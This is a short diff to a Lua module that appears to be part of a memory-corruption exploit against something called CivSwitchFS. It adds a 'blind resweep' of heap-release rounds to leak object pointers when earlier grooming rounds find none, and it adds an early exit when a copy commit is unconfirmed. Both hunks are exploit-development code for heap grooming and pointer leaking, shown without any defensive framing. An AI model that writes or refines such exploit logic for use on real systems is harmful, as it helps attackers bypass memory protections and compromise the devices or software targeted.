@@ -375,6 +375,25 @@ function M.release_neighbors_and_find_pointers(rt, fs, setup, config, alias_res,
         end
     end
 
+    -- Optional blind resweep (CivSwitchFS 1.7.8 BLIND_RESWEEP_ATTEMPTS):
+    -- when every round above came back with 0 candidates, run N extra
+    -- release sweeps on fresh owner offsets without firing any wave or
+    -- opening/closing handles. Default 0 = skipped (original behavior).
+    local resweep_count = math_floor(tonumber(_G.S2_BLIND_RESWEEP or 0) or 0)
+    if resweep_count < 0 then resweep_count = 0 end
+    if resweep_count > 2 then resweep_count = 2 end
+    if #pointer_candidates == 0 and resweep_count > 0 and #owners > 0 and stats.prefixMismatch == 0 then
+        for si = 1, resweep_count do
+            if has_strong() then break end
+            local next_idx = groom_rounds + si
+            local base = ((groom_rounds - 1) + si) * config.ALIAS_OFFSET
+            if not run_release_round(next_idx, "resweep-" .. tostring(si), owners, base, true) then
+                log(str_format("LEAK: resweep-%d stopped early (prefix/read check failed)", si))
+                break
+            end
+        end
+    end
+
     table.sort(pointer_candidates, function(a, b)
         if a.strength ~= b.strength then return a.strength > b.strength end
         if a.target ~= b.target then return a.target < b.target end
@@ -641,6 +660,9 @@ function M.qualify_and_promote(rt, fs, setup, config, campaign_state, alias_res,
     if not skip_period_probe then
         alias_res.activeReadOffset = 0x28000
         period_ok = M.qualify_cache_bucket_period(rt, fs, setup, config, campaign_state, candidate_handle, prime_hex, log_fn, should_stop, period_ctrl_pre)
+    end
+    if not period_ok and campaign_state and campaign_state.copyCommitUnconfirmed == true then
+        return {ok = false, failureReason = "commit-not-confirmed"}
     end
     if not period_ok then
         log("PERIOD: 0x28000 unqualified; trying 0x500000 bucket period")
